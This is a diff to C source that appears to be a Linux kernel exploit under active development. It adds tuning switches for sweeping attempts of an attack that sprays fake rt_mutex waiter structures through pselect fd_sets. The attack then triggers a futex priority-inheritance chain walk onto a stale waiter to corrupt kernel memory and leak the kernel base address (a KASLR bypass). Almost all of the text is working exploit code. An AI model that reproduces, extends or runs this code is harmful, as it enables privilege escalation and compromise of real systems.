@@ -22,6 +22,33 @@ static int slide_effective_delay(void) {
 }
 atomic_int slide_attempt_no = 0;
 
+/* Sweep knobs (one build, N experiments):
+ *   SLIDE_WALK=off|sched|futex|full   consumer trigger selection
+ *   SLIDE_FAKE=full|noowner           fake_lock tree/owner shape
+ *   SLIDE_PAINT_LINKS=0|1             paint waiter words 0..5 or leave stale
+ *   SLIDE_ATTEMPTS=N                  attempts per run (default 1 for sweeps)
+ */
+int slide_walk_mode(void) {
+  static int mode = -1;
+  if (mode < 0) {
+    const char *m = getenv("SLIDE_WALK");
+    if (m && !strcmp(m, "off")) mode = 0;
+    else if (m && !strcmp(m, "sched")) mode = 1;
+    else if (m && !strcmp(m, "futex")) mode = 2;
+    else mode = 3;
+  }
+  return mode;
+}
+
+int slide_paint_links(void) {
+  static int v = -1;
+  if (v < 0) {
+    const char *m = getenv("SLIDE_PAINT_LINKS");
+    v = (m && !strcmp(m, "0")) ? 0 : 1;
+  }
+  return v;
+}
+
 static uint32_t slide_f_wait;
 static uint32_t slide_f_pi_target;
 static uint32_t slide_f_pi_chain;
@@ -137,6 +164,7 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   FD_ZERO(ex);
 
   int words_per_set = slide_pselect_words_per_set();
+  int paint_links = slide_paint_links();
   struct slide_waiter_word {
     int word;
     uint64_t value;
@@ -153,8 +181,13 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     {8, FAKE_WAITER_PRIO, "prio"},
     {9, 0, "deadline"},
   };
+  pr_info("slide fdsets paint_links=%d words=%zu\n",
+          paint_links, sizeof(words) / sizeof(words[0]));
   for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
     struct slide_waiter_word *w = &words[i];
+    if (!paint_links && w->word <= 5) {
+      continue;
+    }
     slide_pselect_put_waiter_word(
         in, out, ex, words_per_set, w->word, w->value, w->name);
   }
@@ -384,19 +417,39 @@ consume_fire:
       usleep(slide_effective_delay());
     }
 
+    int mode = slide_walk_mode();
+    {
+      pr_info("slide consumer mode=%d (0=off 1=sched 2=futex 3=full) waiter_tid=%d\n",
+              mode, atomic_load(&slide_waiter_tid));
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+    }
+    if (mode == 0) {
+      atomic_store(&slide_consume_stop, 1);
+      while (atomic_load(&slide_consume_go)) {
+        __asm__ volatile("yield" ::: "memory");
+      }
+      return NULL;
+    }
+
     int tid = atomic_load(&slide_waiter_tid);
-    int calls = atomic_load(&slide_consume_calls);
-    int entered = atomic_load(&slide_consume_enter_sched) + 1;
-    atomic_store(&slide_consume_enter_sched, entered);
-    atomic_store(&slide_consume_calls, calls + 1);
-    errno = 0;
-    long ret = sched_setattr_tid(tid, (calls % 19) + 1);
-    int saved_errno = errno;
-    atomic_store(&slide_consume_last_sched_ret, (int)ret);
-    atomic_store(&slide_consume_last_sched_errno, saved_errno);
-    if (ret == 0) {
-      int sched_ok = atomic_load(&slide_consume_sched_ok) + 1;
-      atomic_store(&slide_consume_sched_ok, sched_ok);
+    if (mode == 1 || mode == 3) {
+      pr_info("slide consumer sched firing tid=%d\n", tid);
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+      int calls = atomic_load(&slide_consume_calls);
+      int entered = atomic_load(&slide_consume_enter_sched) + 1;
+      atomic_store(&slide_consume_enter_sched, entered);
+      atomic_store(&slide_consume_calls, calls + 1);
+      errno = 0;
+      long ret = sched_setattr_tid(tid, (calls % 19) + 1);
+      int saved_errno = errno;
+      atomic_store(&slide_consume_last_sched_ret, (int)ret);
+      atomic_store(&slide_consume_last_sched_errno, saved_errno);
+      if (ret == 0) {
+        int sched_ok = atomic_load(&slide_consume_sched_ok) + 1;
+        atomic_store(&slide_consume_sched_ok, sched_ok);
+      }
+      pr_info("slide consumer sched done ret=%ld errno=%d\n", ret, saved_errno);
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
     }
     /*
      * 4.19: a nice-only change never enters rt_mutex_adjust_pi (the
@@ -406,12 +459,17 @@ consume_fire:
      * consumer -> f_pi_target(owner) -> owner blocked on f_pi_chain
      * (owned by the waiter thread) -> waiter->pi_blocked_on = STALE
      * waiter -> waiter->lock = fake_lock -> the erase-write machinery.
+     * NOTE (audit): sched/core.c rt_mutex_adjust_pi CAN also fire the
+     * walk when prio changes cross the waiter-equal check.
      */
-    {
+    if (mode == 2 || mode == 3) {
+      pr_info("slide consumer walk firing (futex LOCK_PI timed 30ms)\n");
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
       struct timespec ft = {.tv_sec = 0, .tv_nsec = 30 * 1000 * 1000};
       errno = 0;
       long fret = futex_op(&slide_f_pi_target, FUTEX_LOCK_PI, 0, &ft, NULL, 0);
       pr_info("slide consumer futex walk ret=%ld errno=%d\n", fret, errno);
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
       if (fret == 0) {
         futex_op(&slide_f_pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
       }
@@ -617,7 +675,17 @@ uint64_t slide_child_leak_stext(void) {
 }
 
 int slide_leak_kernel_base(void) {
-  for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
+  int max_attempts = SLIDE_MAX_ATTEMPTS;
+  {
+    const char *v = getenv("SLIDE_ATTEMPTS");
+    if (v && *v) {
+      int n = atoi(v);
+      if (n >= 1 && n <= 100) {
+        max_attempts = n;
+      }
+    }
+  }
+  for (int attempt = 1; attempt <= max_attempts; attempt++) {
     atomic_store(&slide_attempt_no, attempt);
     {
       char uptime_buf[64] = "unknown";
@@ -635,7 +703,7 @@ int slide_leak_kernel_base(void) {
       }
       int eff_delay = slide_effective_delay();
       pr_info("slide attempt %d/%d page_base=%016zx lock=%016zx w0=%016zx task=%016zx delay=%d uptime=%s\n",
-              attempt, SLIDE_MAX_ATTEMPTS, (size_t)page_base, (size_t)fake_lock, (size_t)fake_w0, (size_t)fake_task, eff_delay, uptime_buf);
+              attempt, max_attempts, (size_t)page_base, (size_t)fake_lock, (size_t)fake_w0, (size_t)fake_task, eff_delay, uptime_buf);
       pr_info("slide attempt %d: fork+pipe enter (out_page logged by child)\n", attempt);
       fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
     }
